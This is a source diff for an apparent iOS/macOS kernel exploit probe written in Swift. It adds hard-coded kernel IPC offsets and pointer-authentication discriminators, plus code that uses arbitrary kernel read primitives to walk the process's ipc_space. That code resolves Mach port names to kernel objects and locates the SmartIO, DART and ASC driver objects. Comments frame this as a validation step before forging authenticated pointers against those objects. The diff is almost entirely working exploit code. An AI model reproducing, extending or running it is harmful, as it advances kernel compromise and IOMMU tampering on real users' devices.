@@ -76,6 +76,40 @@ final class AGXUATProbe {
         static let markerC: UInt32           = 0xC6C0FFEE
     }
 
+    /// IPC offsets verified against the 26.0.1 kernelcache (2026-12-13):
+    ///
+    ///   task+0x310        itk_space   pacda/autda key A, div 0x8280
+    ///                     (task_deallocate_internal @ 0xfffffff00800656c)
+    ///   ipc_space+0x10    is_refcnt   (ldadd -0x40)
+    ///   ipc_space+0x48    is_table    autda key A, div 0xb8b5, zone-tagged
+    ///                     (ipc_entry_grow_table @ 0xfffffff007f8f650)
+    ///   ipc_space+0x50    is_task     pacda key A, div 0xc547
+    ///                     (ipc_task_init @ 0xfffffff007fc7804)
+    ///   sizeof(ipc_entry) 0x18; ie_object +0x00, ie_bits +0x08, ie_next +0x0c
+    ///   ipc_port+0x00     io_bits (low byte = kobject type < 0x2e)
+    ///   ipc_port+0x08     PAC'd pointer, autda mod port|((io_bits+0x61bd)<<48)
+    ///                     (ipc_port_destroy @ 0xfffffff007fa13e0)
+    ///   ipc_port+0x50     ip_kobject, autda mod (port+0x50)|((type^0x5a)<<48)
+    ///                     (ipc_kobject_require_panic @ 0xfffffff0087af6b0)
+    private enum IPC {
+        static let taskItkSpace: UInt64    = 0x310
+        static let spaceScanLo: UInt64     = 0x2f0
+        static let spaceScanHi: UInt64     = 0x340
+        static let spaceRefcnt: UInt64     = 0x10
+        static let spaceIsTable: UInt64    = 0x48
+        static let spaceIsTask: UInt64     = 0x50
+        static let entrySize: UInt64       = 0x18
+        static let entryIeObject: UInt64   = 0x00
+        static let entryIeBits: UInt64     = 0x08
+        static let entryIeNext: UInt64     = 0x0c
+        static let portKobject: UInt64     = 0x50
+        /// zalloc/SMR tag bit used by is_table (bit 38 on this build).
+        static let taggedTableBit: UInt64  = 0x0000_0040_0000_0000
+        static let maxEntryIndex: UInt64   = 0x2_0000
+        static let ieBitsGenMask: UInt32   = 0xff00_0000
+        static let ieBitsTypeMask: UInt32  = 0x001f_0000
+    }
+
     private struct PTEInfo {
         var va: UInt64 = 0
         var ttbr: UInt64 = 0
@@ -157,7 +191,7 @@ final class AGXUATProbe {
         emit(String(format: "kernbase=0x%llx slide=0x%llx", kernbase, slide))
 
         if focusOnly {
-            smartIOVptrConfirm2()
+            ipcPortDiagnose()
             emit("FOCUS: done")
             return
         }
@@ -1489,6 +1523,290 @@ final class AGXUATProbe {
             }
         }
         emit("CONF2: done")
+    }
+
+    // MARK: - IPC port diagnosis (read-only; never calls autda)
+
+    /// Heap-range test for zalloc objects. Earlier probes used `ds_isvalid`
+    /// alone, which accepts the whole 0xffffff.. range; this is deliberately
+    /// tighter so the task-offset scan cannot dereference text or gaps.
+    private func plausibleHeapVA(_ value: UInt64) -> Bool {
+        (value & 0x7) == 0 &&
+            value >= 0xffff_ffd8_0000_0000 &&
+            value < 0xffff_fff0_0000_0000
+    }
+
+    /// Mirror of the kernel's own is_table decode in ipc_entry_grow_table:
+    /// bit 38 is the zalloc tag. Large allocation: base = value & ~0x1f,
+    /// size = ((value & 0x10) | 0x20) << (value & 0xf). Otherwise the size is
+    /// the low 14 bits shifted by 14 and the tag bit is set in the base.
+    private func decodeTaggedTable(_ value: UInt64) -> (base: UInt64, size: UInt64) {
+        if (value & IPC.taggedTableBit) != 0 {
+            let base = value & ~UInt64(0x1f)
+            let size = ((value & 0x10) | 0x20) << (value & 0xf)
+            return (base, size)
+        }
+        let base = (value & ~UInt64(0x3fff)) | IPC.taggedTableBit
+        let size = (value & 0x3fff) << 14
+        return (base, size)
+    }
+
+    private func ioPath(_ service: UInt32) -> String {
+        var pathBuf = [CChar](repeating: 0, count: 512)
+        _ = "IOService".withCString { plane in
+            ioRegistryEntryGetPath?(service, plane, &pathBuf)
+        }
+        return pathBuf.withUnsafeBufferPointer { String(cString: $0.baseAddress!) }
+    }
+
+    /// Scan only task+0x2f0..0x340. A candidate must be a plausible heap
+    /// pointer, have `xpaci([space+0x50]) == task`, and decode an is_table.
+    private func ipcSpaceScan(task: UInt64) -> [UInt64] {
+        var candidates: [UInt64] = []
+        var off = IPC.spaceScanLo
+        while off <= IPC.spaceScanHi {
+            let raw = ds_kread64(task &+ off)
+            let ptr = ds_kreadptr(task &+ off)
+            guard raw != 0, ds_isvalid(ptr), plausibleHeapVA(ptr) else {
+                if raw != 0 {
+                    emit(String(format: "SPC: +0x%llx raw=0x%llx ptr=0x%llx skip",
+                                off, raw, ptr))
+                }
+                off += 8
+                continue
+            }
+            let isTaskRaw = ds_kread64(ptr &+ IPC.spaceIsTask)
+            let isTask = ds_kreadptr(ptr &+ IPC.spaceIsTask)
+            if isTask == task {
+                let refcnt = ds_kread32(ptr &+ IPC.spaceRefcnt)
+                let tableRaw = ds_kread64(ptr &+ IPC.spaceIsTable)
+                let table = ds_kreadptr(ptr &+ IPC.spaceIsTable)
+                let dec = decodeTaggedTable(table)
+                let ok = ds_isvalid(dec.base) && plausibleHeapVA(dec.base)
+                emit(String(format: "SPC: +0x%llx ptr=0x%llx refcnt=0x%x is_task_raw=0x%llx is_task=0x%llx table_raw=0x%llx table=0x%llx base=0x%llx size=0x%llx %@",
+                            off, ptr, refcnt, isTaskRaw, isTask, tableRaw,
+                            table, dec.base, dec.size, ok ? "CANDIDATE" : "bad-table"))
+                if ok { candidates.append(ptr) }
+            } else {
+                emit(String(format: "SPC: +0x%llx ptr=0x%llx is_task_raw=0x%llx is_task=0x%llx no-match",
+                            off, ptr, isTaskRaw, isTask))
+            }
+            off += 8
+        }
+        return candidates
+    }
+
+    private func ipcTable(space: UInt64) -> (base: UInt64, size: UInt64)? {
+        let raw = ds_kread64(space &+ IPC.spaceIsTable)
+        let ptr = ds_kreadptr(space &+ IPC.spaceIsTable)
+        let dec = decodeTaggedTable(ptr)
+        emit(String(format: "TBL: space=0x%llx is_table_raw=0x%llx is_table=0x%llx base=0x%llx size=0x%llx",
+                    space, raw, ptr, dec.base, dec.size))
+        guard ds_isvalid(dec.base), plausibleHeapVA(dec.base) else {
+            emit("TBL: decoded base is not a plausible heap pointer")
+            return nil
+        }
+        guard dec.size >= IPC.entrySize, dec.size <= 0x40_0000 else {
+            emit("TBL: decoded size out of range")
+            return nil
+        }
+        return (dec.base, dec.size)
+    }
+
+    /// Resolve a Mach port name through the verified ipc_space. The generation
+    /// check is what proves the entry really belongs to this name; without it a
+    /// stale index yields an unrelated object (the B50/B51 failure mode).
+    private func ipcPortLookup(_ name: UInt32, table: UInt64, size: UInt64,
+                               label: String) -> UInt64? {
+        let idx = UInt64(name >> 8)
+        let gen = UInt64(name & 0xff) << 24
+        let end = (idx &+ 1) &* IPC.entrySize
+        guard idx < IPC.maxEntryIndex, end <= size else {
+            emit(String(format: "ENT %@: name=0x%x idx=%llu gen=0x%llx end=0x%llx size=0x%llx REJECT(bound)",
+                        label, name, idx, gen, end, size))
+            return nil
+        }
+        let entry = table &+ idx &* IPC.entrySize
+        let objRaw = ds_kread64(entry &+ IPC.entryIeObject)
+        let bits = ds_kread32(entry &+ IPC.entryIeBits)
+        let next = ds_kread32(entry &+ IPC.entryIeNext)
+        let port = ds_kreadptr(entry &+ IPC.entryIeObject)
+        let bitsGen = UInt64(bits & IPC.ieBitsGenMask)
+        let bitsType = (bits & IPC.ieBitsTypeMask) >> 16
+        emit(String(format: "ENT %@: name=0x%x idx=%llu gen=0x%llx entry=0x%llx ie_object_raw=0x%llx ie_bits=0x%x ie_gen=0x%llx ie_type=%u ie_next=0x%x port=0x%llx",
+                    label, name, idx, gen, entry, objRaw, bits, bitsGen,
+                    bitsType, next, port))
+        guard bitsGen == gen else {
+            emit("ENT \(label): GENERATION MISMATCH (entry does not belong to this name)")
+            return nil
+        }
+        guard bitsType != 0 else {
+            emit("ENT \(label): ie_bits type == 0 (empty/dead entry)")
+            return nil
+        }
+        guard ds_isvalid(port), plausibleHeapVA(port) else {
+            emit("ENT \(label): port is not a plausible heap pointer")
+            return nil
+        }
+        return port
+    }
+
+    /// Print the raw ipc_port window and the unauthenticated (xpaci) kobject /
+    /// vptr. No autda here: the modifier is only applied after the port object
+    /// has been validated by the caller.
+    @discardableResult
+    private func ipcPortInspect(_ port: UInt64, label: String,
+                                expectedVTable: UInt64) -> UInt64 {
+        let ioBits = ds_kread32(port)
+        let refs = ds_kread32(port &+ 4)
+        let type = UInt64(ioBits & 0xff)
+        let typeOk = type > 0 && type < 0x2e
+        let recvRaw = ds_kread64(port &+ 0x08)
+        let recv = ds_kreadptr(port &+ 0x08)
+        let p48 = ds_kread64(port &+ 0x48)
+        let kobjRaw = ds_kread64(port &+ IPC.portKobject)
+        let kobj = ds_kreadptr(port &+ IPC.portKobject)
+        emit(String(format: "PRT %@: io_bits=0x%x refs=0x%x type=0x%llx type_ok=%@ recv8_raw=0x%llx recv8=0x%llx +0x48=0x%llx kobj_raw=0x%llx kobj=0x%llx",
+                    label, ioBits, refs, type, typeOk ? "yes" : "NO",
+                    recvRaw, recv, p48, kobjRaw, kobj))
+        var d = ""
+        var o: UInt64 = 0
+        while o < 0x60 {
+            d += String(format: " %llx", ds_kread64(port &+ o))
+            o += 8
+        }
+        emit("PRT \(label) raw:\(d)")
+        guard kobj != 0, ds_isvalid(kobj), plausibleHeapVA(kobj) else {
+            emit("PRT \(label): no usable kobject")
+            return 0
+        }
+        let vpRaw = ds_kread64(kobj)
+        let vp = ds_kreadptr(kobj)
+        emit(String(format: "PRT %@: vptr_raw=0x%llx vptr=0x%llx expected=0x%llx %@",
+                    label, vpRaw, vp, expectedVTable,
+                    expectedVTable != 0 && vp == expectedVTable ? "MATCH" : "no-match"))
+        return kobj
+    }
+
+    private func ipcPortDiagnose() {
+        emit("IPC DIAG: read-only, no autda")
+        guard loadIOKit() else { emit("IPC DIAG: no IOKit"); return }
+        let slide = ds_get_kernel_slide()
+        let task = ds_get_our_task()
+        emit(String(format: "IPC DIAG: task=0x%llx slide=0x%llx", task, slide))
+        guard ds_isvalid(task), plausibleHeapVA(task) else {
+            emit("IPC DIAG: task pointer rejected")
+            return
+        }
+
+        let rawSlot = ds_kread64(task &+ IPC.taskItkSpace)
+        let slot = ds_kreadptr(task &+ IPC.taskItkSpace)
+        emit(String(format: "IPC DIAG: task+0x310 raw=0x%llx ptr=0x%llx", rawSlot, slot))
+
+        let candidates = ipcSpaceScan(task: task)
+        emit("IPC DIAG: candidates=\(candidates.count)")
+        let space: UInt64
+        if let c = candidates.first {
+            space = c
+        } else if ds_isvalid(slot), plausibleHeapVA(slot) {
+            emit("IPC DIAG: no verified candidate; using task+0x310")
+            space = slot
+        } else {
+            emit("IPC DIAG: no ipc_space")
+            return
+        }
+        emit(String(format: "IPC DIAG: space=0x%llx (equals task+0x310: %@)",
+                    space, space == slot ? "yes" : "no"))
+        guard let table = ipcTable(space: space) else { return }
+
+        // Self-test: mach_task_self() must resolve to a port whose kobject is
+        // this task. If it does not, the IPC chain is wrong and we must not
+        // touch any SIO/DART object.
+        let selfName = mach_task_self_
+        emit(String(format: "IPC DIAG: mach_task_self=0x%x", selfName))
+        guard let selfPort = ipcPortLookup(selfName, table: table.base,
+                                           size: table.size, label: "task-self") else {
+            emit("IPC DIAG: SELF-TEST lookup failed - aborting")
+            return
+        }
+        let selfKobj = ipcPortInspect(selfPort, label: "task-self", expectedVTable: 0)
+        let selfOk = selfKobj == task
+        emit("IPC DIAG: SELF-TEST kobj==task: \(selfOk ? "YES" : "NO")")
+        guard selfOk else {
+            emit("IPC DIAG: ABORT (IPC chain untrusted; no autda attempted)")
+            return
+        }
+
+        var smartPort: UInt64 = 0
+        var dartPort: UInt64 = 0
+
+        if let m = "AppleSmartIO".withCString({ ioServiceMatching?($0) }),
+           let getServices = ioServiceGetMatchingServices {
+            var iter: UInt32 = 0
+            if getServices(0, m, &iter) == 0 {
+                var seen = 0
+                while seen < 8 {
+                    let svc = ioIteratorNext?(iter) ?? 0
+                    if svc == 0 { break }
+                    seen += 1
+                    let path = ioPath(svc)
+                    emit(String(format: "SIO: svc=0x%x path=%@", svc, path))
+                    if path.contains("AppleSmartIO"), smartPort == 0,
+                       let p = ipcPortLookup(svc, table: table.base,
+                                             size: table.size, label: "SmartIO") {
+                        smartPort = p
+                        _ = ipcPortInspect(p, label: "SmartIO",
+                                           expectedVTable: 0xffff_fff0_07d5_92d0 &+ slide)
+                    }
+                    _ = ioObjectRelease?(svc)
+                }
+                _ = ioObjectRelease?(iter)
+            }
+        }
+
+        if let m = "AppleT8110DART".withCString({ ioServiceMatching?($0) }),
+           let getServices = ioServiceGetMatchingServices {
+            var iter: UInt32 = 0
+            if getServices(0, m, &iter) == 0 {
+                var seen = 0
+                while seen < 32 {
+                    let svc = ioIteratorNext?(iter) ?? 0
+                    if svc == 0 { break }
+                    seen += 1
+                    let path = ioPath(svc)
+                    if path.contains("dart-sio"), dartPort == 0 {
+                        emit(String(format: "DART: svc=0x%x path=%@", svc, path))
+                        if let p = ipcPortLookup(svc, table: table.base,
+                                                 size: table.size, label: "DART") {
+                            dartPort = p
+                            _ = ipcPortInspect(p, label: "DART",
+                                               expectedVTable: 0xffff_fff0_07d6_32d8 &+ slide)
+                        }
+                    }
+                    _ = ioObjectRelease?(svc)
+                }
+                _ = ioObjectRelease?(iter)
+            }
+        }
+
+        if let fromPath = ioRegistryEntryFromPath {
+            let path = "IOService:/AppleARMPE/arm-io@10F00000/AppleT812xIO/sio@36400000/AppleASCWrapV6"
+            let entry = path.withCString { fromPath(0, $0) }
+            emit(String(format: "ASC: entry=0x%x", entry))
+            if entry != 0 {
+                if let p = ipcPortLookup(entry, table: table.base,
+                                         size: table.size, label: "ASC") {
+                    _ = ipcPortInspect(p, label: "ASC",
+                                       expectedVTable: 0xffff_fff0_07b3_2aa0 &+ slide)
+                }
+                _ = ioObjectRelease?(entry)
+            }
+        }
+
+        emit(String(format: "IPC DIAG: SmartIO=0x%llx DART=0x%llx same=%@",
+                    smartPort, dartPort,
+                    (smartPort != 0 && smartPort == dartPort) ? "YES" : "no"))
+        emit("IPC DIAG: done")
     }
 
     private func smartIOPortKobjectFind() {
